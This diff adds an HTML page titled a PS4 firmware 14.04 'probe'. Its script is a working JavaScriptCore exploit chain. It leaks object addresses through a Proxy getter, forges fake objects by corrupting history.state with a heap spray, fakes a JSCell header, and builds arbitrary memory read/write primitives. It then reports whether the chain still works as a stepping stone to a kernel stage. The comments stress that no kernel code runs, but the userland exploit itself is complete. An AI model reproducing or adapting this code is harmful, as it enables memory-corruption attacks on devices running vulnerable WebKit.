@@ -1,0 +1,412 @@
+<!doctype html>
+<html class="landing" lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width,initial-scale=1" />
+    <title>ps4 · 14.04 probe</title>
+    <link rel="stylesheet" href="style.css" />
+    <style>
+      .stage { display:flex; justify-content:space-between; gap:10px; font:11px/1.7 var(--mono); color:var(--dim); border-bottom:1px solid var(--line); padding:2px 0; }
+      .stage b { color:var(--fg); font-weight:400; }
+      .ok { color:var(--ok); } .bad { color:var(--err); } .wait { color:var(--dim); }
+      #log { max-height: 260px; }
+      .row2 { display:flex; gap:8px; align-items:center; }
+      .row2 .btn { flex:1; }
+    </style>
+  </head>
+  <body>
+    <div id="brand">
+      <b>14.04 probe</b>
+      <span class="credit">stage 1 · userland</span>
+    </div>
+
+    <div class="shell">
+      <main class="panel">
+        <p class="lede">JSC primitive self-test — <strong>no kernel code runs</strong></p>
+
+        <div class="field"><span>firmware</span><b id="fwline">detecting…</b></div>
+
+        <div id="stages" style="margin:10px 0 12px;"></div>
+
+        <div class="row2">
+          <button class="btn" id="run" type="button">run probe</button>
+          <button class="btn" id="copy" type="button">copy log</button>
+        </div>
+
+        <p class="status" id="status">idle</p>
+        <pre class="log" id="log"></pre>
+
+        <a href="./" style="display:block;text-align:center;margin-top:10px;font:11px/1 var(--mono);color:var(--dim);text-decoration:none;">← launcher</a>
+      </main>
+    </div>
+
+    <script>
+    (function () {
+      "use strict";
+
+      /* ============================================================
+         Constants — read from WebKitty src/wobkot/ps4/impl.js.
+         14.04 resolves through the proxy walk to these buckets:
+           k_*    -> 14.02  (k_kl_lock 0xe6c30, k_jmp 0xcf3f44)
+           wk_*   -> 11.02  (m_byteOffset 0x20, m_mode 0x28, ab size 0x30)
+         ============================================================ */
+      var IMPL = {
+        wk_TypedArray_m_byteOffset: 0x20,
+        wk_TypedArray_m_mode: 0x28,
+        wk_ArrayBuffer_m_contents_m_sizeInBytes: 0x30
+      };
+
+      /* ============================================================
+         BInt — verbatim semantics from src/wobkot/misc.js
+         ============================================================ */
+      function BInt() {
+        var hi = 0, lo = 0, a = arguments;
+        if (a.length === 2) { hi = a[0]; lo = a[1]; }
+        else if (a.length === 1) {
+          var v = a[0];
+          if (typeof v === "number") {
+            if (Number.isNaN(v)) throw new TypeError("NaN");
+            if (Number.isInteger(v)) {
+              lo = v >>> 0;
+              hi = Math.floor(v / 0x100000000) >>> 0;
+            } else {
+              BInt.View.setFloat64(0, v, true);
+              lo = BInt.View.getUint32(0, true);
+              hi = BInt.View.getUint32(4, true);
+            }
+          } else if (typeof v === "string") {
+            if (v.charCodeAt(0) === 0x30 && v.charCodeAt(1) === 0x78) v = v.slice(2);
+            if (v.length > 0x10 || !/^[0-9a-fA-F]*$/.test(v)) throw new RangeError("bad hex");
+            v = v.padStart(16, "0");
+            hi = parseInt(v.slice(0, 8), 16);
+            lo = parseInt(v.slice(8), 16);
+          } else if (v !== null && Number.isInteger(v.lo) && Number.isInteger(v.hi)) {
+            lo = v.lo >>> 0; hi = v.hi >>> 0;
+          } else throw new TypeError("unsupported BInt value");
+        }
+        this.lo = lo >>> 0;
+        this.hi = hi >>> 0;
+      }
+      BInt.View = new DataView(new ArrayBuffer(8));
+      BInt.New = function (hi, lo) { var b = new BInt(); b.hi = hi >>> 0; b.lo = lo >>> 0; return b; };
+      BInt.prototype.add = function (v) {
+        v = v instanceof BInt ? v : new BInt(v);
+        var lo = this.lo + v.lo, carry = lo > 0xffffffff ? 1 : 0;
+        return BInt.New(this.hi + v.hi + carry, lo);
+      };
+      BInt.prototype.sub = function (v) {
+        v = v instanceof BInt ? v : new BInt(v);
+        var borrow = this.lo < v.lo ? 1 : 0;
+        return BInt.New(this.hi - v.hi - borrow, this.lo - v.lo);
+      };
+      BInt.prototype.eq = function (v) {
+        v = v instanceof BInt ? v : new BInt(v);
+        return this.hi === v.hi && this.lo === v.lo;
+      };
+      BInt.prototype.toString = function () {
+        return "0x" + this.hi.toString(16).padStart(8, "0") + this.lo.toString(16).padStart(8, "0");
+      };
+
+      DataView.prototype.getBInt = function (off, le) {
+        var lo = DataView.prototype.getUint32.call(this, off, le);
+        var hi = DataView.prototype.getUint32.call(this, off + 4, le);
+        return le ? BInt.New(hi, lo) : BInt.New(lo, hi);
+      };
+      DataView.prototype.setBInt = function (off, value, le) {
+        value = value instanceof BInt ? value : new BInt(value);
+        if (le) {
+          DataView.prototype.setUint32.call(this, off, value.lo, true);
+          DataView.prototype.setUint32.call(this, off + 4, value.hi, true);
+        } else {
+          DataView.prototype.setUint32.call(this, off, value.hi, false);
+          DataView.prototype.setUint32.call(this, off + 4, value.lo, false);
+        }
+      };
+
+      /* ============================================================
+         arw — verbatim from src/wobkot/userland.js, with stage hooks
+         ============================================================ */
+      var arw = {
+        leak: { obj: 0 },
+        leak_addr: undefined,
+        master: new Uint32Array(6),
+        victim: new DataView(new ArrayBuffer(0x30)),
+
+        init: function () {
+          stage(1, "leak/addrof getter");
+          function addrof() {
+            var objs = arguments;
+            class Leaker { leak() { return super.foo; } }
+            Leaker.prototype.__proto__ = new Proxy({}, {
+              get: function (t, p, receiver) { return receiver; }
+            });
+            var leakFn = Leaker.prototype.leak;
+            var scope = (function () { return leakFn.call({}); })();
+
+            var getter = function () {};
+            for (var i = 0; i < 0x10000; i++) getter[i] = i;
+            for (var i = 0; i < objs.length; i++) getter[i] = objs[i];
+
+            Object.defineProperty(scope, "a", { get: getter, configurable: true });
+            var leakSymbol = Object(scope.a);
+            var leakStr = leakSymbol.toString().slice(7);
+
+            var out = new Array(objs.length);
+            var view = new DataView(new ArrayBuffer(8));
+            for (var i = 0; i < objs.length; i++) {
+              for (var j = 0; j < 4; j++) {
+                var c = leakStr.charCodeAt(i * 4 + j);
+                view.setUint8(j * 2, c & 0xff);
+                view.setUint8(j * 2 + 1, c >> 8);
+              }
+              out[i] = view.getBInt(0, true);
+            }
+            return out;
+          }
+
+          function fakeobj(addr) {
+            log("    fakeobj: history.replaceState(crafted)");
+            var crafted = new Array(0x10000);
+            var spray = new Array(crafted.length - 3);
+            var i = 0;
+            spray[i++] = BigInt(1);
+            spray[i++] = new ArrayBuffer(0x400000);
+            spray[i++] = new ArrayBuffer(0x400000);
+            for (; i < spray.length; i++) spray[i] = {};
+
+            crafted[0] = spray;
+            crafted[1] = {};
+            crafted[2] = crafted;
+            crafted[crafted.length - 6] = -64000;
+
+            var s1 = new Uint32Array(spray[1]);
+            var s2 = new Uint32Array(spray[2]);
+            for (var j = 0; j < s1.length; j += 2) {
+              s1[j] = addr.lo;
+              s1[j + 1] = addr.hi;
+            }
+            s2.set(s1);
+
+            history.replaceState(crafted, "");
+            var corrupted = history.state;
+            if (!corrupted || corrupted.length !== 0x50001) {
+              throw new Error("history.state.length != 0x50001 (got " + (corrupted && corrupted.length) + ")");
+            }
+            history.replaceState(null, "");
+            return corrupted[2];
+          }
+
+          // forged Int32Array JSCell header
+          var jscell = new DataView(new ArrayBuffer(8));
+          jscell.setInt32(0, 0x80, true);   // StructureID
+          jscell.setUint8(4, 0);            // IndexingType::NonArray
+          jscell.setUint8(5, 0x2c);         // JSType::Int32ArrayType
+          jscell.setUint8(6, 6);            // TypeInfo flags + NaN boxing
+          jscell.setUint8(7, 1);            // CellType::DefinitelyWhite
+
+          // real impl_map 11.02 helper, 14.04 resolves to it
+          function make_fake_container(jscellValue) {
+            var container = {
+              jscell: jscellValue,
+              butterfly: null,
+              vector: arw.victim,
+              length_and_mode: true
+            };
+            delete container.butterfly;
+            return container;
+          }
+
+          stage(3, "forge container + addrof");
+          var container = make_fake_container(jscell.getFloat64(0, true));
+          var res = addrof(arw.leak, arw.master, arw.victim, container);
+          var leak_addr = res[0], master_addr = res[1], victim_addr = res[2], container_addr = res[3];
+          if (victim_addr.eq(0) && container_addr.eq(0)) {
+            throw new Error("addrof returned 0 — structure-ID leak did not fire");
+          }
+          arw.leak_addr = leak_addr;
+          note("leak " + leak_addr + "  victim " + victim_addr + "  container " + container_addr);
+
+          stage(4, "fakeobj(container+0x10)");
+          var fake_addr = container_addr.add(0x10);
+          var fake = fakeobj(fake_addr);
+          var dummy = new Uint32Array(7);
+
+          // caches fake structureID into OpGetByVal profile; run twice to avoid GC crash
+          var results = new Array(2);
+          for (var i2 = 0; i2 < 2; i2++) {
+            var arr = i2 === 0 ? fake : dummy;
+            results[i2] = arr[6];
+          }
+          if (results[0] !== arw.victim.byteLength) {
+            throw new Error("victim length mismatch (" + results[0] + " != " + arw.victim.byteLength + ")");
+          }
+
+          stage(5, "master vector + mode=Oversize");
+          for (var i3 = 0; i3 < 2; i3++) {
+            var arr2 = i3 === 0 ? fake : dummy;
+            arr2[4] = master_addr.lo;
+            arr2[5] = master_addr.hi;
+          }
+
+          arw.victim.setBInt(0x10, victim_addr, true);
+          arw.victim.setUint32(IMPL.wk_TypedArray_m_mode, 1, true);  // OversizeTypedArray
+
+          arw.master.buffer;  // WastefulTypedArray: stop m_vector free on GC
+
+          stage(6, "swap fake jscell for valid one");
+          var dummy_addr = arw.addrof(dummy);
+          var dummy_jscell = arw.view(dummy_addr).getBInt(0, true);
+          arw.view(fake_addr).setBInt(0, dummy_jscell, true);
+
+          stage(7, "fix_victim length = -1");
+          var v_addr = arw.addrof(arw.victim);
+          arw.view(v_addr).setInt32(0x18, -1, true);
+        },
+
+        view: function (addr) {
+          if (addr.eq(0)) throw new Error("arw.view: empty address");
+          this.master[4] = addr.lo;
+          this.master[5] = addr.hi;
+          return this.victim;
+        },
+        addrof: function (obj) {
+          this.leak.obj = obj;
+          return this.view(this.leak_addr).getBInt(0x10, true);
+        },
+        fakeobj: function (addr) {
+          this.view(this.leak_addr).setBInt(0x10, addr, true);
+          return this.leak.obj;
+        }
+      };
+
+      /* ============================================================
+         UI
+         ============================================================ */
+      var STAGES = [
+        "addrof getter leak",
+        "fakeobj / history.state",
+        "forge container",
+        "fake array read",
+        "master vector + mode",
+        "swap jscell",
+        "fix victim length"
+      ];
+      var $ = function (id) { return document.getElementById(id); };
+      var logEl = $("log"), statusEl = $("status"), stagesEl = $("stages");
+      var lines = [];
+
+      function log(msg, cls) {
+        lines.push(msg);
+        var d = document.createElement("div");
+        d.textContent = msg;
+        if (cls) d.className = cls;
+        logEl.appendChild(d);
+        logEl.scrollTop = logEl.scrollHeight;
+      }
+      function note(msg) { log("    " + msg); }
+
+      function resetStages() {
+        stagesEl.innerHTML = "";
+        STAGES.forEach(function (name, i) {
+          var row = document.createElement("div");
+          row.className = "stage";
+          row.id = "s" + (i + 1);
+          row.innerHTML = '<b>' + (i + 1) + ". " + name + '</b><span class="wait">waiting</span>';
+          stagesEl.appendChild(row);
+        });
+      }
+      function mark(n, state) {
+        var row = $("s" + n);
+        if (!row) return;
+        var span = row.querySelector("span");
+        span.className = state === "ok" ? "ok" : state === "bad" ? "bad" : "wait";
+        span.textContent = state === "ok" ? "ok" : state === "bad" ? "FAILED" : "waiting";
+      }
+      function stage(n, label) {
+        mark(n, "ok");
+        log("[" + n + "/7] " + label);
+      }
+
+      /* ============================================================
+         Detect + run
+         ============================================================ */
+      function detect() {
+        var ua = navigator.userAgent || "";
+        if (!/PlayStation 4/.test(ua)) return null;
+        var m = /PlayStation\s+4\/(\d+)\.(\d+)/.exec(ua);
+        if (!m) return null;
+        return { major: parseInt(m[1], 10), minor: parseInt(m[2], 16) };
+      }
+
+      /* expose for offline inspection only — no kernel code here */
+      try { window.__probe = arw; } catch (e) {}
+
+      var fw = detect();
+      resetStages();
+
+      var label = fw ? fw.major + "." + fw.minor.toString(16).padStart(2, "0") : null;
+
+      if (!fw) {
+        $("fwline").textContent = "not a PS4";
+        log("detected pc!");
+        statusEl.textContent = "pc";
+        statusEl.className = "status err";
+      } else {
+        $("fwline").innerHTML = "<span class='ok'>" + label + "</span>";
+      }
+
+      $("run").addEventListener("click", function () {
+        if (!fw) return;
+        logEl.textContent = "";
+        lines = [];
+        resetStages();
+        statusEl.textContent = "running";
+        statusEl.className = "status busy";
+
+        setTimeout(function () {
+          var started = Date.now();
+          try {
+            arw.init();
+
+            // end-to-end check: identity roundtrip
+            var probeObj = { tag: "roundtrip" };
+            var addr = arw.addrof(probeObj);
+            var back = arw.fakeobj(addr);
+            if (back !== probeObj) throw new Error("fakeobj roundtrip returned a different object");
+            note("roundtrip ok @ " + addr);
+
+            log("");
+            log("RESULT: JSC primitive ALIVE on " + label + " (" + (Date.now() - started) + " ms)", "ok");
+            log("meaning: the 14.02 WebKit bug survived 14.04 — kernel stage is viable", "ok");
+            statusEl.textContent = "primitive alive";
+            statusEl.className = "status ok";
+          } catch (err) {
+            var m = /\[?(\d)\/7\]/.exec(lines.join(" "));
+            log("");
+            log("RESULT: FAILED — " + err.message, "bad");
+            log("meaning: this stage is patched or the layout shifted on 14.04", "bad");
+            statusEl.textContent = "failed";
+            statusEl.className = "status err";
+          }
+        }, 50);
+      });
+
+      $("copy").addEventListener("click", function () {
+        var text = lines.join("\n");
+        function fallback() {
+          var ta = document.createElement("textarea");
+          ta.value = text;
+          document.body.appendChild(ta);
+          ta.select();
+          try { document.execCommand("copy"); } catch (e) {}
+          document.body.removeChild(ta);
+        }
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+          navigator.clipboard.writeText(text).catch(fallback);
+        } else fallback();
+        statusEl.textContent = "log copied";
+      });
+    })();
+    </script>
+  </body>
+</html>
